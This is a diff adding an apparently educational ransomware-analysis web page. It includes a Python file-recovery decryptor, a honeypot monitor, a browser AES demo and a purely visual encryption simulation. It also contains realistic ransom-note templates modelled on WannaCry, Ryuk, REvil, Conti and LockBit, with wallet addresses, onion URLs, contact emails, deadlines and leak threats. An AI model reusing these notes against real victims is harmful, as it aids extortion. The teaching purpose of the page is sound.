+    <span class="kw">def</span> <span class="fn">alert</span>(self, message: str):
+        logging.critical(<span class="st">f"🚨 HONEYPOT TRIGGERED: {message}"</span>)
+        <span class="cm"># In production: call SIEM webhook, page SOC on-call</span>
+        <span class="cm"># self.notify_soc(message)</span>
+
+    <span class="kw">def</span> <span class="fn">continuous_monitor</span>(self, interval_secs=<span class="nm">5</span>):
+        logging.<span class="fn">info</span>(<span class="st">"[*] Honeypot monitor active — checking every 5 seconds"</span>)
+        <span class="kw">while True</span>:
+            self.<span class="fn">check_integrity</span>()
+            time.<span class="fn">sleep</span>(interval_secs)
+
+<span class="kw">if</span> __name__ == <span class="st">'__main__'</span>:
+    hm = <span class="fn">HoneypotManager</span>()
+    hm.<span class="fn">deploy_canaries</span>()
+    hm.<span class="fn">continuous_monitor</span>()
+    </div></div>
+  </div>
+
+  <div id="py-decrypt" style="display:none">
+    <div class="card"><div class="card-hd"><i class="ti ti-brand-python" style="color:var(--grn)"></i> decryptor.py — File Recovery Tool</div>
+    <div class="code">
+<span class="cm">#!/usr/bin/env python3</span>
+<span class="cm">"""Decryption tool — restores files encrypted by ransomware_concept.py"""</span>
+<span class="kw">import</span> os, logging
+<span class="kw">from</span> pathlib <span class="kw">import</span> Path
+<span class="kw">from</span> cryptography.hazmat.primitives.ciphers <span class="kw">import</span> Cipher, algorithms, modes
+<span class="kw">from</span> cryptography.hazmat.primitives.asymmetric <span class="kw">import</span> padding
+<span class="kw">from</span> cryptography.hazmat.primitives <span class="kw">import</span> hashes, serialization
+<span class="kw">from</span> cryptography.hazmat.primitives.padding <span class="kw">import</span> PKCS7
+
+logging.<span class="fn">basicConfig</span>(level=logging.INFO, format=<span class="st">'%(asctime)s %(message)s'</span>)
+
+ENCRYPTED_EXT = <span class="st">".edu_locked"</span>
+
+<span class="kw">class</span> <span class="fn">DecryptionEngine</span>:
+    <span class="cm">"""Decrypts files encrypted by the simulation — requires RSA private key"""</span>
+
+    <span class="kw">def</span> __init__(self, private_key_path: str):
+        <span class="kw">with</span> open(private_key_path, <span class="st">'rb'</span>) <span class="kw">as</span> f:
+            self.private_key = serialization.<span class="fn">load_pem_private_key</span>(
+                f.<span class="fn">read</span>(), password=<span class="kw">None</span>
+            )
+        logging.<span class="fn">info</span>(<span class="st">"[+] RSA private key loaded successfully"</span>)
+
+    <span class="kw">def</span> <span class="fn">decrypt_aes_key</span>(self, encrypted_key: bytes) -> tuple:
+        <span class="cm">"""Use RSA private key to recover the AES key + IV"""</span>
+        key_iv_bundle = self.private_key.<span class="fn">decrypt</span>(
+            encrypted_key,
+            padding.<span class="fn">OAEP</span>(
+                mgf=padding.<span class="fn">MGF1</span>(algorithm=hashes.<span class="fn">SHA256</span>()),
+                algorithm=hashes.<span class="fn">SHA256</span>(),
+                label=<span class="kw">None</span>
+            )
+        )
+        aes_key = key_iv_bundle[:<span class="nm">32</span>]  <span class="cm"># First 32 bytes = AES key</span>
+        iv      = key_iv_bundle[<span class="nm">32</span>:]  <span class="cm"># Last 16 bytes = IV</span>
+        <span class="kw">return</span> aes_key, iv
+
+    <span class="kw">def</span> <span class="fn">decrypt_data</span>(self, ciphertext: bytes, key: bytes, iv: bytes) -> bytes:
+        <span class="cm">"""AES-256-CBC decrypt"""</span>
+        cipher = <span class="fn">Cipher</span>(algorithms.<span class="fn">AES</span>(key), modes.<span class="fn">CBC</span>(iv))
+        dec = cipher.<span class="fn">decryptor</span>()
+        padded = dec.<span class="fn">update</span>(ciphertext) + dec.<span class="fn">finalize</span>()
+        unpadder = <span class="fn">PKCS7</span>(<span class="nm">128</span>).<span class="fn">unpadder</span>()
+        <span class="kw">return</span> unpadder.<span class="fn">update</span>(padded) + unpadder.<span class="fn">finalize</span>()
+
+    <span class="kw">def</span> <span class="fn">decrypt_file</span>(self, filepath: Path) -> bool:
+        <span class="kw">try</span>:
+            data = filepath.<span class="fn">read_bytes</span>()
+            <span class="cm"># Parse file format: [4-byte key_len][encrypted_key][ciphertext]</span>
+            key_len = int.<span class="fn">from_bytes</span>(data[:<span class="nm">4</span>], <span class="st">'big'</span>)
+            enc_aes_key = data[<span class="nm">4</span>:<span class="nm">4</span>+key_len]
+            ciphertext  = data[<span class="nm">4</span>+key_len:]
+
+            aes_key, iv = self.<span class="fn">decrypt_aes_key</span>(enc_aes_key)
+            plaintext   = self.<span class="fn">decrypt_data</span>(ciphertext, aes_key, iv)
+
+            original_path = filepath.<span class="fn">with_suffix</span>(<span class="st">''</span>)
+            original_path.<span class="fn">write_bytes</span>(plaintext)
+            filepath.<span class="fn">unlink</span>()  <span class="cm"># Remove .edu_locked file</span>
+            logging.<span class="fn">info</span>(f<span class="st">f"Restored: {original_path.name}"</span>)
+            <span class="kw">return True</span>
+        <span class="kw">except</span> Exception <span class="kw">as</span> e:
+            logging.<span class="fn">error</span>(f<span class="st">f"Failed to decrypt {filepath}: {e}"</span>)
+            <span class="kw">return False</span>
+
+    <span class="kw">def</span> <span class="fn">decrypt_directory</span>(self, directory: str) -> int:
+        targets = list(Path(directory).<span class="fn">rglob</span>(f<span class="st">f"*{ENCRYPTED_EXT}"</span>))
+        logging.<span class="fn">info</span>(f<span class="st">f"Found {len(targets)} encrypted files to restore"</span>)
+        restored = <span class="fn">sum</span>(<span class="nm">1</span> <span class="kw">for</span> t <span class="kw">in</span> targets <span class="kw">if</span> self.<span class="fn">decrypt_file</span>(t))
+        logging.<span class="fn">info</span>(f<span class="st">f"Restored {restored}/{len(targets)} files"</span>)
+        <span class="kw">return</span> restored
+
+<span class="kw">if</span> __name__ == <span class="st">'__main__'</span>:
+    engine = <span class="fn">DecryptionEngine</span>(<span class="st">"private_key.pem"</span>)
+    count = engine.<span class="fn">decrypt_directory</span>(<span class="st">r"C:\TestFiles"</span>)
+    print(f<span class="st">f"\n[✓] Recovery complete. {count} files restored."</span>)
+    </div></div>
+  </div>
+</div>
+
+  </div><!-- /content -->
+</div><!-- /main -->
+</div><!-- /shell -->
+
+<script>
+// ── Navigation ──────────────────────────────────────────────
+const META={
+  overview:{t:'Overview',s:'Educational Ransomware Analysis Platform'},
+  lifecycle:{t:'Attack Lifecycle',s:'6-Stage Ransomware Kill Chain'},
+  sandbox:{t:'Sandbox Setup',s:'VirtualBox Isolated Environment Guide'},
+  encryption:{t:'Encryption Demo',s:'AES-256 + RSA-2048 Hybrid Cryptography'},
+  filesystem:{t:'File System Simulation',s:'Observe encryption behaviour on dummy files'},
+  ransomnote:{t:'Ransom Note Lab',s:'Anatomy of extortion demands'},
+  families:{t:'Malware Families',s:'Historical & current ransomware analysis'},
+  evasion:{t:'Evasion Techniques',s:'Anti-analysis & detection bypass methods'},
+  network:{t:'C2 Communication',s:'Command & control architecture'},
+  prevention:{t:'Prevention Framework',s:'Defence-in-depth against ransomware'},
+  response:{t:'IR Playbook',s:'Incident response for active ransomware'},
+  python:{t:'Python Code',s:'Educational encryption, detection & honeypot scripts'},
+};
+function goto(page,btn){
+  document.querySelectorAll('.page').forEach(p=>p.classList.remove('active'));
+  document.getElementById('page-'+page).classList.add('active');
+  document.querySelectorAll('.nav').forEach(n=>n.classList.remove('active'));
+  if(btn)btn.classList.add('active');
+  const m=META[page];
+  document.getElementById('pageTitle').textContent=m.t;
+  document.getElementById('pageSub').textContent=m.s;
+  if(page==='filesystem')initFS();
+  if(page==='ransomnote')updateRansomNote();
+}
+
+// ── Lifecycle tabs ────────────────────────────────────────────
+function switchLCTab(idx,btn){
+  document.querySelectorAll('.lc-tab').forEach((t,i)=>t.style.display=i===idx?'block':'none');
+  document.querySelectorAll('#lcTabs .tab').forEach(t=>t.classList.remove('active'));
+  if(btn)btn.classList.add('active');
+}
+
+// ── Python tabs ───────────────────────────────────────────────
+function switchPyTab(name,btn){
+  ['enc','detect','honeypot','decrypt'].forEach(n=>document.getElementById('py-'+n).style.display=n===name?'block':'none');
+  document.querySelectorAll('.tabs .tab').forEach(t=>t.classList.remove('active'));
+  if(btn)btn.classList.add('active');
+}
+
+// ── Encryption Demo (browser SubtleCrypto) ────────────────────
+let cryptoKey=null, cryptoIV=null, lastCipher=null;
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+
+async function encryptDemo(){
+  const pt=document.getElementById('plaintext').value;
+  if(!pt){alert('Enter some text to encrypt.');return;}
+  document.getElementById('encProgWrap').style.display='block';
+  document.getElementById('decBtn').disabled=true;
+
+  const steps=['Generating 256-bit AES key…','Generating random IV…','Padding plaintext (PKCS7)…','Running AES-256-CBC…','RSA-protecting the AES key…'];
+  for(let i=0;i<steps.length;i++){
+    const pct=Math.round(((i+1)/steps.length)*100);
+    document.getElementById('encProgFill').style.width=pct+'%';
+    document.getElementById('encProgMsg').textContent=steps[i];
+    document.getElementById('encProgPct').textContent=pct+'%';
+    await sleep(300);
+  }
+
+  const enc=new TextEncoder();
+  const data=enc.encode(pt);
+  cryptoIV=crypto.getRandomValues(new Uint8Array(16));
+  cryptoKey=await crypto.subtle.generateKey({name:'AES-CBC',length:256},true,['encrypt','decrypt']);
+  const raw=await crypto.subtle.exportKey('raw',cryptoKey);
+  const hex=Array.from(new Uint8Array(raw)).map(b=>b.toString(16).padStart(2,'0')).join('');
+  document.getElementById('encKey').value=hex;
+  lastCipher=await crypto.subtle.encrypt({name:'AES-CBC',iv:cryptoIV},cryptoKey,data);
+  const cipherArr=new Uint8Array(lastCipher);
+  const b64=btoa(String.fromCharCode(...cipherArr));
+
+  document.getElementById('plainBox').textContent=pt;
+  document.getElementById('plainBox').className='enc-box plain';
+  document.getElementById('cipherBox').textContent=b64;
+  document.getElementById('cipherBox').className='enc-box encrypted';
+  document.getElementById('encArrow').textContent='🔒';
+  document.getElementById('encStatus').innerHTML='<span style="color:var(--red)">⚠ Encrypted. Original content is now unreadable without the AES key.</span>';
+  document.getElementById('decBtn').disabled=false;
+}
+
+async function decryptDemo(){
+  if(!cryptoKey||!lastCipher){alert('Encrypt first.');return;}
+  const dec=new TextDecoder();
+  const pt=await crypto.subtle.decrypt({name:'AES-CBC',iv:cryptoIV},cryptoKey,lastCipher);
+  document.getElementById('plainBox').textContent=dec.decode(pt);
+  document.getElementById('plainBox').className='enc-box decrypted';
+  document.getElementById('cipherBox').className='enc-box encrypted';
+  document.getElementById('encArrow').textContent='🔓';
+  document.getElementById('encStatus').innerHTML='<span style="color:var(--grn)">✓ Decrypted successfully using the stored AES key.</span>';
+}
+
+function resetEncDemo(){
+  cryptoKey=null;cryptoIV=null;lastCipher=null;
+  document.getElementById('encKey').value='';
+  document.getElementById('plainBox').textContent='Plaintext will appear here…';
+  document.getElementById('plainBox').className='enc-box plain';
+  document.getElementById('cipherBox').textContent='Ciphertext will appear here…';
+  document.getElementById('cipherBox').className='enc-box encrypted';
+  document.getElementById('encArrow').textContent='↓';
+  document.getElementById('encProgWrap').style.display='none';
+  document.getElementById('decBtn').disabled=true;
+  document.getElementById('encStatus').textContent='Enter text and click Encrypt to begin.';
+}
+
+// ── File System Simulation ────────────────────────────────────
+const FS={
+  'C:\\TestFiles\\':['Documents','Pictures','Reports','Database'],
+  'Documents':['salary_report_2024.docx','employee_list.xlsx','contracts_Q3.pdf','meeting_notes.txt'],
+  'Pictures':['family_photo.jpg','company_logo.png','profile.jpg','screenshot.png'],
+  'Reports':['annual_report.pdf','q3_financials.xlsx','audit_log.csv','projections.pptx'],
+  'Database':['customers.db','orders.sql','inventory.json','backup.zip'],
+};
+const TARGET_EXTS=['.docx','.xlsx','.pdf','.txt','.jpg','.png','.db','.sql','.csv','.json','.zip','.pptx'];
+let fsState={};
+let fsRunning=false;
+
+function initFS(){
+  if(Object.keys(fsState).length)return;
+  Object.keys(FS).forEach(dir=>{
+    if(Array.isArray(FS[dir])){
+      FS[dir].forEach(f=>{ fsState[dir+'/'+f]='plain'; });
+    }
+  });
+  renderFS();
+  renderExtBadges();
+}
+
+function renderFS(){
+  const tree=document.getElementById('fsTree');
+  let html='';
+  html+=`<div class="fs-item"><span class="fs-dir"><i class="ti ti-folder-open"></i> C:\\TestFiles\\</span></div>`;
+  Object.keys(FS).forEach(dir=>{
+    if(dir==='C:\\TestFiles\\')return;
+    const items=FS[dir];
+    html+=`<div class="fs-item" style="padding-left:16px"><span class="fs-dir"><i class="ti ti-folder"></i> ${dir}/</span></div>`;
+    items.forEach(f=>{
+      const key=dir+'/'+f;
+      const state=fsState[key]||'plain';
+      const encName=f.replace(/\.[^.]+$/,'.LOCKED');
+      if(state==='encrypted'){
+        html+=`<div class="fs-item" style="padding-left:32px" id="fi-${btoa(key).replace(/=/g,'')}"><span class="fs-lock">🔒</span> <span class="fs-enc">${f}</span> → <span class="fs-lock">${encName}</span></div>`;
+      } else {
+        html+=`<div class="fs-item" style="padding-left:32px" id="fi-${btoa(key).replace(/=/g,'')}"><i class="ti ti-file" style="color:var(--tx3)"></i> <span class="fs-file">${f}</span></div>`;
+      }
+    });
+  });
+  tree.innerHTML=html;
+}
+
+function renderExtBadges(){
+  const div=document.getElementById('extBadges');
+  TARGET_EXTS.forEach(e=>{
+    div.innerHTML+=`<span class="badge b-r">${e}</span>`;
+  });
+}
+
+async function runFSSim(){
+  if(fsRunning)return;
+  fsRunning=true;
+  Object.keys(fsState).forEach(k=>fsState[k]='plain');
+  renderFS();
+  document.getElementById('fsProg').style.display='block';
+  document.getElementById('decryptAllBtn').disabled=true;
+  document.getElementById('fsLog').innerHTML='';
+  const log=document.getElementById('fsLog');
+
+  const allFiles=Object.keys(fsState);
+  let done=0;
+  const addLog=(msg,cls='color:var(--tx3)')=>{
+    log.innerHTML+=`<div style="${cls}">${new Date().toLocaleTimeString()} ${msg}</div>`;
+    log.scrollTop=log.scrollHeight;
+  };
+
+  addLog('[*] Scanning filesystem for target file types…','color:var(--tea)');
+  await sleep(400);
+  addLog(`[+] Found ${allFiles.length} target files across ${Object.keys(FS).length-1} directories`,'color:var(--yel)');
+  await sleep(300);
+  addLog('[*] Contacting C2 server for RSA public key…','color:var(--tea)');
+  await sleep(500);
+  addLog('[+] RSA-2048 public key received. Beginning encryption…','color:var(--red)');
+  await sleep(200);
+
+  for(const key of allFiles){
+    const parts=key.split('/');
+    const fname=parts[parts.length-1];
+    fsState[key]='encrypted';
+    done++;
+    const pct=Math.round((done/allFiles.length)*100);
+    document.getElementById('fsProgFill').style.width=pct+'%';
+    document.getElementById('fsProgMsg').textContent=`Encrypting ${fname}…`;
+    document.getElementById('fsProgPct').textContent=pct+'%';
+    addLog(`[ENCRYPTED] ${fname} → ${fname.replace(/\.[^.]+$/,'.LOCKED')}`, 'color:var(--red)');
+    renderFS();
+    await sleep(80);
+  }
+
+  document.getElementById('fsProgMsg').textContent='Encryption complete';
+  addLog(`[✓] ${allFiles.length} files encrypted. Deleting shadow copies…`,'color:var(--red)');
+  await sleep(300);
+  addLog('[✓] VSS shadow copies deleted. Recovery prevented.','color:var(--red)');
+  addLog('[✓] Ransom note written to C:\\TestFiles\\README_DECRYPT.txt','color:var(--ora)');
+
+  updateFsStats(allFiles.length);
+  document.getElementById('decryptAllBtn').disabled=false;
+  fsRunning=false;
+}
+
+async function decryptAll(){
+  const log=document.getElementById('fsLog');
+  const addLog=(msg,cls='color:var(--tx3)')=>{
+    log.innerHTML+=`<div style="${cls}">${new Date().toLocaleTimeString()} ${msg}</div>`;
+    log.scrollTop=log.scrollHeight;
+  };
+  addLog('[*] Loading RSA private key…','color:var(--tea)');
+  await sleep(400);
+  addLog('[+] Private key loaded. Beginning decryption…','color:var(--grn)');
+
+  const allFiles=Object.keys(fsState);
+  for(const key of allFiles){
+    fsState[key]='plain';
+    const parts=key.split('/');
+    addLog(`[RESTORED] ${parts[parts.length-1]}`,'color:var(--grn)');
+    renderFS();
+    await sleep(50);
+  }
+  addLog(`[✓] All ${allFiles.length} files decrypted successfully.`,'color:var(--grn)');
+  document.getElementById('fsProgMsg').textContent='Decryption complete';
+  document.getElementById('decryptAllBtn').disabled=true;
+}
+
+function resetFS(){
+  fsState={};
+  fsRunning=false;
+  document.getElementById('fsProg').style.display='none';
+  document.getElementById('decryptAllBtn').disabled=true;
+  document.getElementById('fsLog').innerHTML='';
+  document.getElementById('fsStats').textContent='Run the simulation to see statistics.';
+  initFS();
+}
+
+function updateFsStats(count){
+  const div=document.getElementById('fsStats');
+  div.innerHTML=`
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px">
+      <div style="background:var(--rd);border:1px solid var(--rb);border-radius:var(--r);padding:10px;text-align:center">
+        <div style="font-size:24px;font-weight:700;color:var(--red);font-family:'JetBrains Mono',monospace">${count}</div>
+        <div style="font-size:10px;color:var(--tx2);text-transform:uppercase">Files Encrypted</div>
+      </div>
+      <div style="background:var(--od);border:1px solid var(--ob);border-radius:var(--r);padding:10px;text-align:center">
+        <div style="font-size:24px;font-weight:700;color:var(--ora);font-family:'JetBrains Mono',monospace">100%</div>
+        <div style="font-size:10px;color:var(--tx2);text-transform:uppercase">Completion</div>
+      </div>
+      <div style="background:var(--bd4);border:1px solid var(--bb);border-radius:var(--r);padding:10px;text-align:center">
+        <div style="font-size:24px;font-weight:700;color:var(--blu);font-family:'JetBrains Mono',monospace">AES-256</div>
+        <div style="font-size:10px;color:var(--tx2);text-transform:uppercase">Algorithm</div>
+      </div>
+      <div style="background:var(--pd);border:1px solid var(--pb);border-radius:var(--r);padding:10px;text-align:center">
+        <div style="font-size:24px;font-weight:700;color:var(--pur);font-family:'JetBrains Mono',monospace">RSA-2048</div>
+        <div style="font-size:10px;color:var(--tx2);text-transform:uppercase">Key Protection</div>
+      </div>
+    </div>
+    <div style="margin-top:10px;font-size:12px;color:var(--red);padding:8px;background:var(--rd);border:1px solid var(--rb);border-radius:var(--r)">
+      ⚠ Without the RSA private key (held by attacker), AES keys cannot be recovered and files remain permanently encrypted.
+    </div>`;
+}
+
+// ── Ransom Notes ───────────────────────────────────────────────
+const NOTES={
+  wannacry:{title:'Ooops, your files have been encrypted!',color:'#ff0033',timer:'72:00:00',
+    body:`What happened to my computer?\n\nYour important files are encrypted.\nMany of your documents, photos, videos, databases, and other files are no longer accessible because they have been encrypted. Maybe you are busy looking for a way to recover your files, but do not waste your time. Nobody can recover your files without our decryption service.\n\nCan I recover my files?\n\nSure. We guarantee that you can recover all your files safely and easily. But you have not so enough time.\n\nYou can decrypt some of your files for free. Try now by clicking <Decrypt>.\n\nHow do I pay?\n\nPayment is accepted in Bitcoin only. Bitcoin address: 13AM4VW2dhxYgXeQepoHkHSQuy6NgaEb94`,
+    btc:'0.1',footer:'Send $300 worth of bitcoin to above address. After confirmation, send your personal installation key.'},
+  ryuk:{title:'RyukReadMe.txt',color:'#ff4400',timer:'48:00:00',
+    body:`YOUR BUSINESS IS AT SERIOUS RISK.\n\nAll your files have been encrypted.\n\nYour company's unique decryption key is stored on our server and works only for your network.\n\nTo obtain your decryption software and unique private key:\n1. Write us to: ryuktoronion@protonmail.com\n2. In subject line write your decryption ID\n3. We will send you instructions for payment\n\nDecryption ID: RYUK-${Math.random().toString(36).substr(2,8).toUpperCase()}\n\nBEWARE:\n- Do not rename encrypted files\n- Do not try to decrypt using third party software — it may cause permanent data loss\n- Your unique key will be destroyed in 48 hours`,
+    btc:'12.5',footer:''},
+  revil:{title:'[RANDOM-ID]-readme.txt',color:'#9900ff',timer:'96:00:00',
+    body:`---=== HELLO FRIEND ===---\n\nYour files are encrypted and currently unavailable.\n\nYour personal ID: ${Math.random().toString(36).substr(2,16).toUpperCase()}\n\n[HOW TO GET BACK YOUR DATA]\n\n1) Download and install Tor Browser from: torproject.org\n2) Open the Tor Browser and visit our site:\n   http://aplebzu47wgazapdqks6vrcv6zcnjppkbxbr6wketf56nf6aq2nmyoyd.onion/${Math.random().toString(36).substr(2,12)}\n3) Follow the instructions on the site.\n\nIMPORTANT: You have 5 days to contact us, after which the price doubles. If you do not contact us within 10 days, your data will be permanently published on our blog.\n\n[DATA LEAK THREAT]\nWe have downloaded your confidential data including: financial documents, databases, HR records, emails. You can view proof of download at our site.`,
+    btc:'5.0',footer:'Do not contact law enforcement or recovery companies — they will only delay the process.'},
+  conti:{title:'CONTI_README.TXT',color:'#00aaff',timer:'120:00:00',
+    body:`If you are reading this, it means that your network was PENETRATED and all files on each host in the network have been ENCRYPTED by the CONTI ransomware group.\n\nAbout us:\n\nWe are CONTI group - a professional team of cybersecurity specialists. We do not have political goals. We are motivated only by money.\n\nWhat happened:\n\nYour security was COMPROMISED. Your data is collected and encrypted.\n\nYour files: all your files encrypted with military grade AES-256 + RSA-4096 algorithm.\nYour data: we downloaded 300GB of your internal data before encryption.\n\nTo restore your network and retrieve your data:\n1. Contact us: conti@onionmail.org\n2. Provide your company name and decryption proof request\n3. We will provide payment instructions\n\nDO NOT:\n- Contact FBI, Interpol, or other law enforcement (waste of time, they cannot help)\n- Hire recovery companies (they just pay us and add markup)\n- Try to decrypt files yourself (permanent damage)`,
+    btc:'25.0',footer:''},
+  lockbit:{title:'!!-Restore-My-Files-!!.txt',color:'#ff6600',timer:'24:00:00',
+    body:`~~~ LockBit 3.0 the world's fastest and most stable ransomware from 2019 ~~~\n\n>>> What happened? <<<\n\nYour files are stolen and encrypted.\nFile recovery is impossible without our software.\n\n>>> What guarantees? <<<\n\nWe value our reputation. If we do not do our work and liabilities, nobody will pay us.\nTo check the ability of returning files, you should go to our website where you can decrypt one file for free.\n\n>>> How to contact us? <<<\n\nVisit our website in Tor Browser:\nhttp://lockbit3olp7oetlc4tl5zydnoluphh7fvdt5oa6mxkdqe6q3i4o3yd.onion/af6d24804cd8e6c6\n\nWarning: If you do not pay within 24 hours, the ransom price doubles.\nIf you do not pay within 5 days, the stolen data will be published.`,
+    btc:'8.0',footer:'We accept: Bitcoin, Monero'},
+};
+
+let timerInterval=null;
+function updateRansomNote(){
+  const family=document.getElementById('rnFamily')?.value||'wannacry';
+  const victim=document.getElementById('rnVictim')?.value||'Target Corp';
+  const amount=document.getElementById('rnAmount')?.value||'3.5';
+  const n=NOTES[family];
+  if(!n)return;
+  const body=n.body.replace(/\$300/g,`${amount} BTC (≈$${(parseFloat(amount)*43000).toLocaleString()})`)
+    .replace('ACME Corporation',victim).replace('Target Corp',victim);
+
+  if(timerInterval)clearInterval(timerInterval);
+  const [h,m,s]=n.timer.split(':').map(Number);
+  let totalSec=h*3600+m*60+s;
+  const div=document.getElementById('ransomNoteDisplay');
+  const render=()=>{
+    const hh=String(Math.floor(totalSec/3600)).padStart(2,'0');
+    const mm=String(Math.floor((totalSec%3600)/60)).padStart(2,'0');
+    const ss=String(totalSec%60).padStart(2,'0');
+    div.innerHTML=`<div class="ransom-note" style="border-color:${n.color}">
+      <div class="note-body">
+        <div class="rn-title" style="color:${n.color}">${n.title}</div>
+        <div class="rn-timer">${hh}:${mm}:${ss} <span style="font-size:12px;color:var(--yel)">until price doubles</span></div>
+        <div style="white-space:pre-wrap;font-size:11px;color:#cc3333;line-height:1.8;margin-bottom:10px">${body}</div>
+        ${n.footer?`<div style="font-size:11px;color:#ff8800;margin-top:8px">${n.footer}</div>`:''}
+        <div style="margin-top:12px;padding:8px;background:#1a0000;border:1px solid #660000;border-radius:4px">
+          <div style="font-size:10px;color:#cc0000;margin-bottom:3px">RANSOM AMOUNT: ${amount} BTC</div>
+          <div class="rn-btc">Bitcoin: 1BvBMSEYstWetqTFn5Au4m4GFg7xJaNVN2 (fictional)</div>
+        </div>
+      </div>
+    </div>`;
+    if(totalSec>0)totalSec--;
+  };
+  render();
+  timerInterval=setInterval(render,1000);
+}
+
+// ── Init ───────────────────────────────────────────────────────
+initFS();
+</script>
+</body>
+</html>
